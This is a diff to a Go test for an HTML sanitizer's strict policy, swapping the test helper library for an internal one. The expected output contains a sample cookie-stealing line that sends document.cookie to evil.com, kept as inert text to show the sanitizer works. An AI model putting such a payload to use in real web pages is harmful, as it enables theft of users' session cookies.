@@ -3,13 +3,12 @@ package policies_test
 import (
 	"testing"
 
+	"github.com/empijei/go-html-sanitizer/internal/testutil"
 	"github.com/empijei/go-html-sanitizer/policies"
-	"github.com/empijei/tst"
 )
 
 func TestStrict(t *testing.T) {
-	a := tst.Go(t)
-	ugcp := a.Do(policies.Strict().Build())
+	ugcp := policies.Strict().MustBuild()
 	got := ugcp.SanitizeString(inMisc)
 	want := `This is safe bold text
 fetch(&#39;http://evil.com/log?c=&#39; + document.cookie);
@@ -20,5 +19,5 @@ Item two with an
 Please enter your data: 
 Text inside an unknown, unallowed tag.
 `
-	a.Is(want, stripWhitespace(got))
+	testutil.Equal(t, want, stripWhitespace(got))
 }
